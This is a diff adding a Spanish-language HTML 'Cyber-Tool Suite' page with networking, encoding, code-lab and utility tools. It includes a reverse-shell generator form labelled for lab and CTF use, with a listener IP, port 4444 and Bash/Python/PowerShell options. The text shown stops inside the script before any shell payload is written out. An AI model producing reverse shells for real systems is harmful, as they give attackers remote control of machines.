@@ -1,0 +1,1251 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>C1D27 // Cyber-Tool Suite v3.0</title>
+  <style>
+    :root {
+      --bg: #070709;
+      --panel: #101015;
+      --yellow: #fcee0a;
+      --cyan: #00f0ff;
+      --red: #ff2a6d;
+      --green: #00ff9d;
+      --text: #f4f4f5;
+      --muted: #9ca3af;
+      --border: rgba(252, 238, 10, 0.35);
+    }
+
+    body.high-contrast {
+      --bg: #000000;
+      --panel: #050505;
+      --yellow: #ffff00;
+      --cyan: #00ffff;
+      --text: #ffffff;
+      --border: #ffff00;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: "Courier New", Courier, monospace;
+    }
+
+    body {
+      background: var(--bg);
+      color: var(--text);
+      min-height: 100vh;
+      overflow-x: hidden;
+      background-image:
+        linear-gradient(rgba(252, 238, 10, 0.04) 1px, transparent 1px),
+        linear-gradient(90deg, rgba(252, 238, 10, 0.04) 1px, transparent 1px);
+      background-size: 28px 28px;
+    }
+
+    body::after {
+      content: "";
+      position: fixed;
+      inset: 0;
+      pointer-events: none;
+      background: repeating-linear-gradient(
+        0deg,
+        rgba(0, 0, 0, 0.14) 0px,
+        rgba(0, 0, 0, 0.14) 1px,
+        transparent 1px,
+        transparent 3px
+      );
+      z-index: 999;
+    }
+
+    /* BOOT SCREEN */
+    #boot-screen {
+      position: fixed;
+      inset: 0;
+      background: #050507;
+      z-index: 1000;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      padding: 24px;
+      color: var(--yellow);
+      transition: opacity 0.45s ease, visibility 0.45s ease;
+    }
+
+    #boot-screen.hidden {
+      opacity: 0;
+      visibility: hidden;
+      pointer-events: none;
+    }
+
+    .boot-box {
+      max-width: 720px;
+      width: 100%;
+      margin: 0 auto;
+      border: 1px solid var(--yellow);
+      background: rgba(10, 10, 14, 0.96);
+      padding: 20px;
+      box-shadow: 0 0 25px rgba(252, 238, 10, 0.18);
+      clip-path: polygon(0 0, calc(100% - 18px) 0, 100% 18px, 100% 100%, 18px 100%, 0 calc(100% - 18px));
+    }
+
+    .boot-header {
+      font-weight: bold;
+      font-size: 0.9rem;
+      border-bottom: 1px solid var(--border);
+      padding-bottom: 8px;
+      margin-bottom: 12px;
+      display: flex;
+      justify-content: space-between;
+    }
+
+    #boot-log {
+      font-size: 0.9rem;
+      line-height: 1.55;
+      min-height: 165px;
+      white-space: pre-wrap;
+    }
+
+    .boot-bar-wrap {
+      margin-top: 14px;
+      height: 10px;
+      border: 1px solid var(--yellow);
+      background: #000;
+    }
+
+    #boot-bar {
+      height: 100%;
+      width: 0%;
+      background: var(--yellow);
+      transition: width 0.15s linear;
+    }
+
+    .skip-btn {
+      margin-top: 14px;
+      background: transparent;
+      color: var(--cyan);
+      border: 1px solid var(--cyan);
+      padding: 8px 14px;
+      cursor: pointer;
+      font-weight: bold;
+    }
+
+    .container {
+      max-width: 1040px;
+      margin: 0 auto;
+      padding: 16px 12px 48px;
+    }
+
+    /* TOPBAR */
+    .topbar {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: center;
+      gap: 10px;
+      border: 1px solid var(--yellow);
+      background: var(--panel);
+      padding: 12px 16px;
+      margin-bottom: 14px;
+      clip-path: polygon(0 0, calc(100% - 14px) 0, 100% 14px, 100% 100%, 0 100%);
+    }
+
+    .brand {
+      font-size: 1.1rem;
+      font-weight: bold;
+      color: var(--yellow);
+    }
+
+    .brand span {
+      color: var(--cyan);
+      font-size: 0.76rem;
+      display: block;
+      font-weight: normal;
+    }
+
+    .top-controls {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 6px;
+    }
+
+    .chip-btn {
+      background: #000;
+      color: var(--yellow);
+      border: 1px solid var(--yellow);
+      padding: 6px 10px;
+      font-size: 0.76rem;
+      font-weight: bold;
+      cursor: pointer;
+    }
+
+    .chip-btn.active {
+      background: var(--yellow);
+      color: #000;
+    }
+
+    /* ASISTENTE c: */
+    .assistant-card {
+      display: grid;
+      grid-template-columns: 108px 1fr;
+      gap: 14px;
+      align-items: center;
+      border: 1px solid var(--yellow);
+      background: linear-gradient(135deg, #121218 0%, #09090d 100%);
+      padding: 14px;
+      margin-bottom: 16px;
+      clip-path: polygon(0 0, 100% 0, 100% calc(100% - 14px), calc(100% - 14px) 100%, 0 100%);
+    }
+
+    .face-box {
+      width: 100px;
+      height: 100px;
+      border: 2px solid var(--yellow);
+      background: #000;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      user-select: none;
+    }
+
+    #assistant-face {
+      font-size: 1.9rem;
+      font-weight: bold;
+      color: var(--yellow);
+      letter-spacing: 2px;
+    }
+
+    .face-tag {
+      font-size: 0.62rem;
+      color: var(--cyan);
+      margin-top: 6px;
+    }
+
+    .assistant-bubble {
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+    }
+
+    .assistant-name {
+      font-size: 0.75rem;
+      color: var(--cyan);
+      font-weight: bold;
+    }
+
+    #assistant-msg {
+      font-size: 0.92rem;
+      line-height: 1.45;
+    }
+
+    .ask-row {
+      display: flex;
+      gap: 6px;
+      flex-wrap: wrap;
+    }
+
+    .ask-row input {
+      flex: 1;
+      min-width: 180px;
+    }
+
+    /* SECCIONES */
+    .section-title {
+      font-size: 0.82rem;
+      color: var(--yellow);
+      text-transform: uppercase;
+      letter-spacing: 1.4px;
+      margin: 16px 0 9px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .section-title::after {
+      content: "";
+      flex: 1;
+      height: 1px;
+      background: var(--border);
+    }
+
+    /* ACCESOS DIRECTOS */
+    .links-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(135px, 1fr));
+      gap: 8px;
+      margin-bottom: 16px;
+    }
+
+    .link-btn {
+      text-decoration: none;
+      background: var(--panel);
+      border: 1px solid var(--border);
+      color: var(--text);
+      padding: 10px 8px;
+      text-align: center;
+      font-weight: bold;
+      font-size: 0.84rem;
+      clip-path: polygon(0 0, calc(100% - 9px) 0, 100% 9px, 100% 100%, 0 100%);
+    }
+
+    .link-btn:hover {
+      background: var(--yellow);
+      color: #000;
+    }
+
+    .link-btn small {
+      display: block;
+      font-size: 0.65rem;
+      font-weight: normal;
+      opacity: 0.8;
+      margin-top: 2px;
+    }
+
+    /* TABS */
+    .tabs {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 6px;
+      margin-bottom: 10px;
+    }
+
+    .tab-btn {
+      background: var(--panel);
+      color: var(--text);
+      border: 1px solid var(--border);
+      padding: 8px 11px;
+      font-size: 0.78rem;
+      font-weight: bold;
+      cursor: pointer;
+    }
+
+    .tab-btn.active {
+      background: var(--yellow);
+      color: #000;
+      border-color: var(--yellow);
+    }
+
+    .tool-panel {
+      display: none;
+      border: 1px solid var(--yellow);
+      background: var(--panel);
+      padding: 14px;
+    }
+
+    .tool-panel.active {
+      display: block;
+    }
+
+    .tool-panel h3 {
+      color: var(--yellow);
+      font-size: 0.98rem;
+      margin-bottom: 10px;
+    }
+
+    .sub-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(260px, 1fr));
+      gap: 12px;
+    }
+
+    .sub-card {
+      border: 1px solid var(--border);
+      background: #08080c;
+      padding: 12px;
+    }
+
+    .sub-card h4 {
+      color: var(--cyan);
+      font-size: 0.85rem;
+      margin-bottom: 8px;
+    }
+
+    .field-row {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 8px;
+      align-items: center;
+      margin-bottom: 10px;
+    }
+
+    label {
+      font-size: 0.8rem;
+      color: var(--cyan);
+    }
+
+    input[type="text"],
+    input[type="number"],
+    textarea,
+    select {
+      background: #050507;
+      color: var(--yellow);
+      border: 1px solid var(--border);
+      padding: 7px 9px;
+      font-size: 0.86rem;
+      width: 100%;
+    }
+
+    .inline-input {
+      width: auto !important;
+      flex: 1;
+      min-width: 140px;
+    }
+
+    .action-btn {
+      background: var(--yellow);
+      color: #000;
+      border: none;
+      padding: 8px 14px;
+      font-weight: bold;
+      cursor: pointer;
+      font-size: 0.82rem;
+    }
+
+    .action-btn.secondary {
+      background: #000;
+      color: var(--cyan);
+      border: 1px solid var(--cyan);
+    }
+
+    .result-box {
+      background: #040406;
+      border: 1px solid var(--border);
+      padding: 10px;
+      margin-top: 8px;
+      font-size: 0.84rem;
+      line-height: 1.5;
+      color: #f4f4f5;
+      word-break: break-all;
+      white-space: pre-wrap;
+    }
+
+    /* CODE LAB */
+    .lang-bar {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 6px;
+      margin-bottom: 10px;
+    }
+
+    .lang-btn {
+      background: #050507;
+      color: var(--cyan);
+      border: 1px solid var(--cyan);
+      padding: 5px 10px;
+      font-size: 0.78rem;
+      font-weight: bold;
+      cursor: pointer;
+    }
+
+    .lang-btn.active {
+      background: var(--cyan);
+      color: #000;
+    }
+
+    .code-grid {
+      display: grid;
+      grid-template-columns: 1.15fr 0.85fr;
+      gap: 10px;
+    }
+
+    @media (max-width: 780px) {
+      .code-grid {
+        grid-template-columns: 1fr;
+      }
+    }
+
+    #code-editor {
+      min-height: 165px;
+      font-size: 0.82rem;
+      line-height: 1.45;
+      color: var(--yellow);
+      background: #040406;
+    }
+
+    .terminal-wrap {
+      border: 1px solid var(--border);
+      background: #030305;
+      padding: 9px;
+      margin-top: 8px;
+    }
+
+    .terminal-out {
+      min-height: 95px;
+      max-height: 200px;
+      overflow-y: auto;
+      font-size: 0.8rem;
+      line-height: 1.45;
+      color: #e5e7eb;
+      white-space: pre-wrap;
+      margin-bottom: 6px;
+    }
+
+    .term-input-row {
+      display: flex;
+      gap: 6px;
+      align-items: center;
+      border-top: 1px solid var(--border);
+      padding-top: 6px;
+    }
+
+    .term-prompt {
+      color: var(--yellow);
+      font-weight: bold;
+      font-size: 0.8rem;
+      white-space: nowrap;
+    }
+
+    #html-preview {
+      width: 100%;
+      height: 175px;
+      border: 1px solid var(--cyan);
+      background: #fff;
+      margin-top: 8px;
+      display: none;
+    }
+
+    .cheat-box {
+      border: 1px solid var(--border);
+      background: #08080c;
+      padding: 9px;
+      max-height: 340px;
+      overflow-y: auto;
+    }
+
+    .cheat-item {
+      border-bottom: 1px solid rgba(252, 238, 10, 0.16);
+      padding: 7px 0;
+    }
+
+    .cheat-title {
+      font-size: 0.76rem;
+      color: var(--cyan);
+      font-weight: bold;
+    }
+
+    .cheat-code {
+      background: #000;
+      color: var(--yellow);
+      padding: 4px 6px;
+      font-size: 0.76rem;
+      margin: 4px 0;
+      display: block;
+      overflow-x: auto;
+      white-space: pre;
+    }
+
+    .mini-btn {
+      background: transparent;
+      color: var(--muted);
+      border: 1px solid var(--border);
+      padding: 2px 6px;
+      font-size: 0.68rem;
+      cursor: pointer;
+    }
+
+    .mini-btn:hover {
+      color: #000;
+      background: var(--yellow);
+    }
+
+    .qr-preview {
+      display: flex;
+      justify-content: center;
+      margin-top: 10px;
+    }
+
+    .qr-preview img {
+      border: 3px solid var(--yellow);
+      background: #fff;
+      padding: 6px;
+      max-width: 210px;
+    }
+
+    .footer {
+      text-align: center;
+      margin-top: 24px;
+      font-size: 0.72rem;
+      color: var(--muted);
+    }
+
+    @media (max-width: 560px) {
+      .assistant-card {
+        grid-template-columns: 1fr;
+        text-align: center;
+      }
+      .face-box {
+        margin: 0 auto;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- BOOT SCREEN -->
+  <div id="boot-screen">
+    <div class="boot-box">
+      <div class="boot-header">
+        <span>C1D27://SYS_BOOT.EXE</span>
+        <span>v3.0.77</span>
+      </div>
+      <div id="boot-log"></div>
+      <div class="boot-bar-wrap"><div id="boot-bar"></div></div>
+      <div style="display:flex; justify-content:flex-end;">
+        <button class="skip-btn" onclick="finishBoot()">[ SALTAR ARRANQUE ]</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="container">
+    <header class="topbar">
+      <div class="brand">
+        C1D27 // CYBER-TOOL SUITE v3.0
+        <span>CIBERSEGURIDAD, REDES, CÓDIGO &amp; SOPORTE TÉCNICO</span>
+      </div>
+      <div class="top-controls">
+        <button id="voice-toggle" class="chip-btn active" onclick="toggleVoice()">VOZ: ON</button>
+        <button id="sfx-toggle" class="chip-btn active" onclick="toggleSFX()">SFX: ON</button>
+        <button class="chip-btn" onclick="toggleContrast()">CONTRASTE</button>
+        <button class="chip-btn" onclick="downloadVCard()">vCard</button>
+        <button class="chip-btn" onclick="startBoot()">REINICIAR</button>
+      </div>
+    </header>
+
+    <!-- ASISTENTE c: -->
+    <section class="assistant-card">
+      <div class="face-box" onclick="petAssistant()" title="Tócame">
+        <div id="assistant-face">c:</div>
+        <div class="face-tag">ASISTENTE</div>
+      </div>
+      <div class="assistant-bubble">
+        <div class="assistant-name">NET-COMPANION // MODO ACTIVO</div>
+        <div id="assistant-msg">Sistema v3.0 listo. Escríbeme una pregunta o elige una herramienta c:</div>
+        <div class="ask-row">
+          <input id="ask-input" type="text" placeholder="Pregúntame algo (ej: nfc, seguridad, chmod, quien eres)..." onkeydown="if(event.key==='Enter') askAssistant()" />
+          <button class="chip-btn active" onclick="askAssistant()">HABLAR</button>
+          <button class="chip-btn" onclick="assistantTip()">TIP</button>
+        </div>
+      </div>
+    </section>
+
+    <!-- ACCESOS DIRECTOS -->
+    <div class="section-title">Accesos Directos</div>
+    <nav class="links-grid">
+      <a class="link-btn" href="https://www.youtube.com" target="_blank" rel="noopener" onclick="beep(620);speakEvent('^u^','Abriendo YouTube.')">YOUTUBE<small>Video &amp; guías</small></a>
+      <a class="link-btn" href="https://www.google.com" target="_blank" rel="noopener" onclick="beep(620);speakEvent('c:','Abriendo Google.')">GOOGLE<small>Búsqueda</small></a>
+      <a class="link-btn" href="https://github.com/angelcidvillarreal" target="_blank" rel="noopener" onclick="beep(620);speakEvent('•̀ᴗ•́','Abriendo GitHub.')">GITHUB<small>Repositorios</small></a>
+      <a class="link-btn" href="https://developer.mozilla.org/es/" target="_blank" rel="noopener" onclick="beep(620);speakEvent('°o°','Abriendo MDN Docs.')">MDN DOCS<small>Documentación</small></a>
+      <a class="link-btn" href="https://www.speedtest.net/es" target="_blank" rel="noopener" onclick="beep(620);speakEvent('•̀ᴗ•́','Listo para medir tu red.')">SPEEDTEST<small>Test de red</small></a>
+      <a class="link-btn" href="https://www.virustotal.com/gui/home/upload" target="_blank" rel="noopener" onclick="beep(620);speakEvent('>_<','Analizando en VirusTotal.')">VIRUSTOTAL<small>Seguridad URL</small></a>
+    </nav>
+
+    <!-- TABS DE HERRAMIENTAS -->
+    <div class="section-title">Suite de Herramientas (9 Módulos)</div>
+    <div class="tabs">
+      <button class="tab-btn active" onclick="openTool('pwd', this)">[1] Contraseñas</button>
+      <button class="tab-btn" onclick="openTool('subnet', this)">[2] Subred IPv4</button>
+      <button class="tab-btn" onclick="openTool('diag', this)">[3] Diagnóstico</button>
+      <button class="tab-btn" onclick="openTool('crypto', this)">[4] Base64 / SHA</button>
+      <button class="tab-btn" onclick="openTool('code', this)">[5] Código &amp; Term</button>
+      <button class="tab-btn" onclick="openTool('sec', this)">[6] Red &amp; Phishing</button>
+      <button class="tab-btn" onclick="openTool('conv', this)">[7] BIN/HEX/chmod</button>
+      <button class="tab-btn" onclick="openTool('qr', this)">[8] QR</button>
+      <button class="tab-btn" onclick="openTool('misc', this)">[9] Ohm &amp; Notas</button>
+    </div>
+
+    <!-- 1. CONTRASEÑAS -->
+    <div id="tool-pwd" class="tool-panel active">
+      <h3>Generador de Contraseñas Seguras</h3>
+      <div class="field-row">
+        <label for="pwd-len">Longitud:</label>
+        <input id="pwd-len" class="inline-input" type="number" min="8" max="64" value="20" />
+        <label><input id="pwd-sym" type="checkbox" checked /> Símbolos</label>
+        <label><input id="pwd-num" type="checkbox" checked /> Números</label>
+        <button class="action-btn" onclick="generatePassword()">GENERAR</button>
+        <button class="action-btn secondary" onclick="copyTextValue(document.getElementById('pwd-out').textContent)">COPIAR</button>
+      </div>
+      <div id="pwd-out" class="result-box">Presiona GENERAR para crear una clave segura local.</div>
+    </div>
+
+    <!-- 2. SUBRED -->
+    <div id="tool-subnet" class="tool-panel">
+      <h3>Calculadora IPv4 / CIDR</h3>
+      <div class="field-row">
+        <input id="ip-input" class="inline-input" type="text" value="192.168.1.10" />
+        <label>/</label>
+        <input id="cidr-input" type="number" min="1" max="30" value="24" style="width:76px;" />
+        <button class="action-btn" onclick="calcSubnet()">CALCULAR</button>
+      </div>
+      <div id="subnet-out" class="result-box">Ingresa una IP y prefijo CIDR.</div>
+    </div>
+
+    <!-- 3. DIAGNÓSTICO -->
+    <div id="tool-diag" class="tool-panel">
+      <h3>Diagnóstico Rápido del Cliente</h3>
+      <div class="field-row">
+        <button class="action-btn" onclick="runDiag()">ANALIZAR DISPOSITIVO</button>
+        <button class="action-btn secondary" onclick="fetchPublicIP()">IP PÚBLICA</button>
+      </div>
+      <div id="diag-out" class="result-box">Toca ANALIZAR DISPOSITIVO para inspeccionar navegador, pantalla y red.</div>
+    </div>
+
+    <!-- 4. BASE64 & SHA-256 -->
+    <div id="tool-crypto" class="tool-panel">
+      <h3>Base64 &amp; Hash SHA-256</h3>
+      <textarea id="crypto-in" rows="3" placeholder="Escribe o pega texto..."></textarea>
+      <div class="field-row" style="margin-top:8px;">
+        <button class="action-btn" onclick="encodeB64()">Base64 COD</button>
+        <button class="action-btn secondary" onclick="decodeB64()">Base64 DEC</button>
+        <button class="action-btn secondary" onclick="makeSHA256()">SHA-256</button>
+      </div>
+      <div id="crypto-out" class="result-box">Resultado local.</div>
+    </div>
+
+    <!-- 5. CÓDIGO & TERMINAL -->
+    <div id="tool-code" class="tool-panel">
+      <h3>Laboratorio de Programación &amp; Terminal</h3>
+      <div class="lang-bar">
+        <button class="lang-btn active" onclick="selectLang('python', this)">Python</button>
+        <button class="lang-btn" onclick="selectLang('csharp', this)">C#</button>
+        <button class="lang-btn" onclick="selectLang('cpp', this)">C++</button>
+        <button class="lang-btn" onclick="selectLang('html', this)">HTML</button>
+        <button class="lang-btn" onclick="selectLang('java', this)">Java</button>
+      </div>
+      <div class="code-grid">
+        <div>
+          <label id="editor-label">Editor — Python</label>
+          <textarea id="code-editor" spellcheck="false"></textarea>
+          <div class="field-row" style="margin-top:8px;">
+            <button class="action-btn" onclick="runCode()">▶ EJECUTAR</button>
+            <button class="action-btn secondary" onclick="resetSample()">PLANTILLA</button>
+            <button class="action-btn secondary" onclick="copyTextValue(document.getElementById('code-editor').value)">COPIAR</button>
+          </div>
+          <iframe id="html-preview" sandbox="allow-scripts"></iframe>
+          <div class="terminal-wrap">
+            <div id="term-out" class="terminal-out">C1D27 DevTerminal lista. Escribe "help" o pulsa ▶ EJECUTAR.</div>
+            <div class="term-input-row">
+              <span class="term-prompt">c1d27@dev:~$</span>
+              <input id="term-cmd" type="text" placeholder="help | run | clear | ls | cheat | whoami" onkeydown="if(event.key==='Enter') execTermCmd()" />
+              <button class="chip-btn" onclick="execTermCmd()">OK</button>
+            </div>
+          </div>
+        </div>
+        <div>
+          <label id="cheat-label">Comandos — Python</label>
+          <div id="cheat-list" class="cheat-box"></div>
+        </div>
+      </div>
+    </div>
+
+    <!-- 6. RED & PHISHING -->
+    <div id="tool-sec" class="tool-panel">
+      <h3>Hacking Ético: Analizador de URL &amp; Reverse Shells (Lab)</h3>
+      <div class="sub-grid">
+        <div class="sub-card">
+          <h4>Detector básico de Phishing / URL</h4>
+          <input id="url-check" type="text" placeholder="https://ejemplo.com/login" />
+          <div class="field-row" style="margin-top:8px;">
+            <button class="action-btn" onclick="analyzeURL()">ANALIZAR URL</button>
+          </div>
+          <div id="url-out" class="result-box">Pega un enlace sospechoso para inspeccionar su dominio y alertas.</div>
+        </div>
+        <div class="sub-card">
+          <h4>Generador Reverse Shell (Solo Lab/CTF)</h4>
+          <div class="field-row">
+            <input id="rs-ip" class="inline-input" type="text" value="10.10.14.5" placeholder="IP Lab" />
+            <input id="rs-port" type="number" value="4444" style="width:90px;" />
+          </div>
+          <select id="rs-type">
+            <option value="bash">Bash</option>
+            <option value="python">Python 3</option>
+            <option value="ps">PowerShell</option>
+          </select>
+          <div class="field-row" style="margin-top:8px;">
+            <button class="action-btn" onclick="genRevShell()">GENERAR</button>
+            <button class="action-btn secondary" onclick="copyTextValue(document.getElementById('rs-out').textContent)">COPIAR</button>
+          </div>
+          <div id="rs-out" class="result-box">Solo para uso educativo en entornos autorizados.</div>
+        </div>
+      </div>
+    </div>
+
+    <!-- 7. CONVERSOR BIN/HEX/CHMOD -->
+    <div id="tool-conv" class="tool-panel">
+      <h3>Conversor Numérico &amp; Permisos Linux (chmod)</h3>
+      <div class="sub-grid">
+        <div class="sub-card">
+          <h4>DEC / BIN / HEX / OCT</h4>
+          <div class="field-row">
+            <input id="num-val" class="inline-input" type="text" value="255" />
+            <select id="num-base" style="width:110px;">
+              <option value="10">DEC</option>
+              <option value="16">HEX</option>
+              <option value="2">BIN</option>
+              <option value="8">OCT</option>
+            </select>
+          </div>
+          <button class="action-btn" onclick="convertNum()">CONVERTIR</button>
+          <div id="num-out" class="result-box">Ingresa un número y selecciona su base.</div>
+        </div>
+        <div class="sub-card">
+          <h4>Calculadora chmod (Linux)</h4>
+          <div class="field-row">
+            <input id="chmod-in" class="inline-input" type="text" value="755" maxlength="3" placeholder="Ej: 755" />
+            <button class="action-btn" onclick="calcChmod()">CALCULAR</button>
+          </div>
+          <div id="chmod-out" class="result-box">Ejemplo: 755 → rwxr-xr-x</div>
+        </div>
+      </div>
+    </div>
+
+    <!-- 8. GENERADOR QR -->
+    <div id="tool-qr" class="tool-panel">
+      <h3>Generador de Código QR</h3>
+      <div class="field-row">
+        <input id="qr-in" class="inline-input" type="text" value="https://angelcidvillarreal.github.io/hakeos/" placeholder="Texto o enlace" />
+        <button class="action-btn" onclick="genQR()">GENERAR QR</button>
+      </div>
+      <div id="qr-out" class="qr-preview"></div>
+    </div>
+
+    <!-- 9. LEY DE OHM & NOTAS -->
+    <div id="tool-misc" class="tool-panel">
+      <h3>Ley de Ohm &amp; Bloc de Notas Local</h3>
+      <div class="sub-grid">
+        <div class="sub-card">
+          <h4>Calculadora Ley de Ohm (Deja 1 vacío)</h4>
+          <div class="field-row">
+            <input id="ohm-v" type="number" step="any" placeholder="Voltaje (V)" />
+            <input id="ohm-i" type="number" step="any" placeholder="Corriente (A)" />
+            <input id="ohm-r" type="number" step="any" placeholder="Resistencia (Ω)" />
+          </div>
+          <button class="action-btn" onclick="calcOhm()">CALCULAR</button>
+          <div id="ohm-out" class="result-box">Escribe 2 valores para calcular el tercero y la potencia (W).</div>
+        </div>
+        <div class="sub-card">
+          <h4>Bloc de Notas (LocalStorage)</h4>
+          <textarea id="notes-area" rows="5" placeholder="Apunta comandos, IPs o pendientes... se guardan en tu navegador."></textarea>
+          <div class="field-row" style="margin-top:8px;">
+            <button class="action-btn" onclick="saveNotes()">GUARDAR</button>
+            <button class="action-btn secondary" onclick="clearNotes()">LIMPIAR</button>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div class="footer">C1D27 // EJECUCIÓN LOCAL · SIN RASTREO · LISTO PARA NFC</div>
+  </div>
+
+  <script>
+    // ---------- SFX RETRO (Web Audio API) ----------
+    let sfxEnabled = true;
+    let audioCtx = null;
+
+    function beep(freq = 540, dur = 0.06) {
+      if (!sfxEnabled) return;
+      try {
+        if (!audioCtx) audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+        const osc = audioCtx.createOscillator();
+        const gain = audioCtx.createGain();
+        osc.type = "square";
+        osc.frequency.value = freq;
+        gain.gain.value = 0.04;
+        osc.connect(gain);
+        gain.connect(audioCtx.destination);
+        osc.start();
+        osc.stop(audioCtx.currentTime + dur);
+      } catch {}
+    }
+
+    function toggleSFX() {
+      sfxEnabled = !sfxEnabled;
+      const b = document.getElementById("sfx-toggle");
+      b.textContent = sfxEnabled ? "SFX: ON" : "SFX: OFF";
+      b.classList.toggle("active", sfxEnabled);
+      if (sfxEnabled) beep(760, 0.08);
+    }
+
+    function toggleContrast() {
+      document.body.classList.toggle("high-contrast");
+      beep(660);
+      assistantMood("•̀ᴗ•́", "Modo de contraste alternado.");
+    }
+
+    function downloadVCard() {
+      beep(700);
+      const vcard = [
+        "BEGIN:VCARD",
+        "VERSION:3.0",
+        "FN:Angel Emilio Cid Villarreal (C1D27)",
+        "TITLE:Ingeniería de Software & Técnico de Sistemas",
+        "URL:https://github.com/angelcidvillarreal",
+        "NOTE:C1D27 // Cyber-Tool Suite",
+        "END:VCARD"
+      ].join("\n");
+      const blob = new Blob([vcard], { type: "text/vcard" });
+      const a = document.createElement("a");
+      a.href = URL.createObjectURL(blob);
+      a.download = "C1D27_Contacto.vcf";
+      a.click();
+      assistantMood("^u^", "Tarjeta de contacto vCard descargada.");
+    }
+
+    // ---------- BOOT ----------
+    const bootLines = [
+      "> INICIALIZANDO KERNEL C1D27 v3.0...",
+      "> VERIFICANDO INTERFAZ NFC: OK",
+      "> CARGANDO 9 MÓDULOS [PWD|CIDR|DIAG|SHA|CODE|SEC|CONV|QR|OHM]...",
+      "> DESPERTANDO ASISTENTE INTERACTIVO ( c: )...",
+      "> ACCESO CONCEDIDO."
+    ];
+    let bootTimer = null;
+    let bootDone = false;
+
+    function startBoot() {
+      bootDone = false;
+      const screen = document.getElementById("boot-screen");
+      const log = document.getElementById("boot-log");
+      const bar = document.getElementById("boot-bar");
+      screen.classList.remove("hidden");
+      log.textContent = "";
+      bar.style.width = "0%";
+      let i = 0;
+      clearInterval(bootTimer);
+      bootTimer = setInterval(() => {
+        if (i < bootLines.length) {
+          log.textContent += bootLines[i] + "\n";
+          i++;
+          bar.style.width = Math.round((i / bootLines.length) * 100) + "%";
+        } else {
+          clearInterval(bootTimer);
+          setTimeout(finishBoot, 380);
+        }
+      }, 360);
+    }
+
+    function finishBoot() {
+      if (bootDone) return;
+      bootDone = true;
+      clearInterval(bootTimer);
+      document.getElementById("boot-screen").classList.add("hidden");
+      beep(880, 0.08);
+      assistantMood("c:", "¡Sistema listo! Pregúntame lo que quieras o elige una herramienta.");
+    }
+
+    // ---------- ASISTENTE Y VOZ ----------
+    let voiceEnabled = true;
+
+    function toggleVoice() {
+      voiceEnabled = !voiceEnabled;
+      const btn = document.getElementById("voice-toggle");
+      btn.textContent = voiceEnabled ? "VOZ: ON" : "VOZ: OFF";
+      btn.classList.toggle("active", voiceEnabled);
+      if (!voiceEnabled && "speechSynthesis" in window) window.speechSynthesis.cancel();
+      else speak("Voz activada.");
+    }
+
+    function speak(text) {
+      if (!voiceEnabled || !("speechSynthesis" in window)) return;
+      window.speechSynthesis.cancel();
+      const u = new SpeechSynthesisUtterance(text);
+      u.lang = "es-MX";
+      u.rate = 1.05;
+      window.speechSynthesis.speak(u);
+    }
+
+    function assistantMood(face, msg) {
+      document.getElementById("assistant-face").textContent = face;
+      document.getElementById("assistant-msg").textContent = msg;
+      speak(msg);
+    }
+
+    function speakEvent(face, msg) { assistantMood(face, msg); }
+
+    function petAssistant() {
+      beep(680);
+      const moods = [
+        ["c:", "¡Aquí estoy! ¿Qué probamos ahora?"],
+        ["^u^", "¡Gracias por saludar!"],
+        ["°o°", "Prueba la pestaña de Red & Phishing si quieres revisar un enlace raro."],
+        ["•̀ᴗ•́", "Puedes descargar mi vCard arriba para guardar mi contacto."]
+      ];
+      const p = moods[Math.floor(Math.random() * moods.length)];
+      assistantMood(p[0], p[1]);
+    }
+
+    function assistantTip() {
+      beep(580);
+      const tips = [
+        "Tip: Usa contraseñas de 16+ caracteres con símbolos.",
+        "Tip: Revisa siempre el dominio real antes de iniciar sesión en un enlace.",
+        "Tip: El permiso chmod 755 da control total al dueño y lectura/ejecución a los demás.",
+        "Tip: En el módulo Código & Term puedes probar HTML en vivo."
+      ];
+      assistantMood("•̀ᴗ•́", tips[Math.floor(Math.random() * tips.length)]);
+    }
+
+    function askAssistant() {
+      const inp = document.getElementById("ask-input");
+      const q = inp.value.trim().toLowerCase();
+      inp.value = "";
+      if (!q) return;
+      beep(600);
+      if (q.includes("hola") || q.includes("hey")) assistantMood("^u^", "¡Hola! Qué bueno verte por aquí c:");
+      else if (q.includes("quien") || q.includes("quién") || q.includes("cid")) assistantMood("•̀ᴗ•́", "Soy el asistente de C1D27: técnico de sistemas, ciberseguridad y desarrollo.");
+      else if (q.includes("nfc")) assistantMood("°o°", "Las etiquetas NTAG215 sirven para enlaces reescribibles o Amiibos permanentes.");
+      else if (q.includes("seguridad") || q.includes("phishing")) assistantMood(">_<", "Nunca escanees un QR o NFC desconocido sin verificar la URL en la pestaña [6].");
+      else if (q.includes("chmod")) assistantMood("•̀ᴗ•́", "Usa la pestaña [7] para convertir números chmod como 755 o 644.");
+      else if (q.includes("tip")) assistantTip();
+      else assistantMood("c:", "Interesante. Prueba usando mis 9 herramientas de abajo para resolverlo.");
+    }
+
+    // ---------- TABS ----------
+    function openTool(id, btn) {
+      beep(520);
+      document.querySelectorAll(".tool-panel").forEach(p => p.classList.remove("active"));
+      document.querySelectorAll(".tab-btn").forEach(b => b.classList.remove("active"));
+      document.getElementById("tool-" + id).classList.add("active");
+      btn.classList.add("active");
+    }
+
+    function copyTextValue(text) {
+      beep(720);
+      navigator.clipboard?.writeText(text).then(() => assistantMood("c:", "Copiado al portapapeles."))
+        .catch(() => assistantMood(">_<", "No se pudo copiar automático."));
+    }
+
+    // ---------- 1. PWD ----------
+    function generatePassword() {
+      beep(640);
+      const len = Math.max(8, Math.min(64, parseInt(document.getElementById("pwd-len").value, 10) || 20));
